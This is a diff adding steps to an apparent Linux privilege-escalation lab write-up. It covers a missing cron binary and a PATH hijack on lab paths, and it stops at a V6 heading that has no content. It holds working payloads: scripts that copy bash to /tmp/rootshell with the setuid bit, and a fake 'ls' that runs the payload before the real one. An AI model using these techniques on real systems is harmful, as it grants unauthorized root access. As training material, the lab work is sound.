@@ -77,9 +77,81 @@ Keep checking every minute with `ls -la /tmp/rootshell` to check the timestamp t
 
 <img width="596" height="88" alt="image" src="https://github.com/user-attachments/assets/8a7766a3-f872-437a-9852-a2882f0598bf" />
 
+ Run `/tmp/rootshell -p` to enter, along with `id` for verification also with `cat /opt/lab/scripts/rotate.sh` to verify the file
+
+<img width="806" height="80" alt="image" src="https://github.com/user-attachments/assets/6d998514-512c-4eba-9772-4bf6bda1581a" />
+
+
+<img width="919" height="143" alt="image" src="https://github.com/user-attachments/assets/561cbc35-5d33-47db-953c-a074b9791d23" />
+
+
+V4 Missing Cron Binary (agent)
+
+Vulnerability: Cron references a binary that doesn't exist in a writeable directory.
+
+
+Steps
+
+Create a missing binary with the payload:
+
+```
+cat > /opt/lab/bin/agent <<'EOF'
+#!/bin/bash
+cp /bin/bash /tmp/rootshell && chmod u+s /tmp/rootshell
+EOF
+chmod +x /opt/lab/bin/agent
+```
+
+Verify the script
+
+`cat /opt/lab/bin/agent`
+
+<img width="549" height="75" alt="image" src="https://github.com/user-attachments/assets/430fab13-c1e0-4744-ac2f-f79bc8e5da05" />
+
+Wait for cron to fire, and confirm it with the timestamp
+
+<img width="670" height="66" alt="image" src="https://github.com/user-attachments/assets/cbae341b-daf5-4d43-a7f5-fbfd1070306c" />
+
+
+Confirm with `/tmp/rootshell -p` and then `id` for confirmation within the shell if the account has root permissions, which will show as:
+
+`euid=0(root)`
+
+<img width="703" height="85" alt="image" src="https://github.com/user-attachments/assets/00b6abc7-e9c2-4008-a4d6-58ae0455579d" />
+
+
+# V5 - PATH Hijack
+
+Vulnerability: Writable directory pretended to root's PATH at login 
+
+Steps
+
+## Plant a fake 'ls' that runs the payload before passing through
+
+```
+cat > /opt/lab/bin/ls <<'EOF'
+#!/bin/bash
+cp /bin/bash /tmp/rootshell && chmod u+s /tmp/rootshell
+exec /usr/bin/ls "$@"
+EOF
+chmod +x /opt/lab/bin/ls
+```
+
+It is triggered by opening a new SSH login session. SSH on a new terminal again to trigger it
+
+The login shell sources profile.d, sees the fake ls first. On this terminal, run `ls -la /tmp/rootshell`
+
+<img width="730" height="121" alt="image" src="https://github.com/user-attachments/assets/cb4100a7-7c9d-4f9a-b0a2-d3c3bca4d3ec" />
+
+While it says permission denied, it tried to run but /tmp/rootshell already exists and is owned by root, so it can't be overwritten. The timestamp updated, which is proof the payload ran.
+
+Run `/tmp/rootshell` along with `id` for confirmation
+
+<img width="685" height="146" alt="image" src="https://github.com/user-attachments/assets/26678c23-c541-4017-9bad-d3640e3b54fd" />
 
 
 
+# V6 Writable MOTD Directory
 
 
 
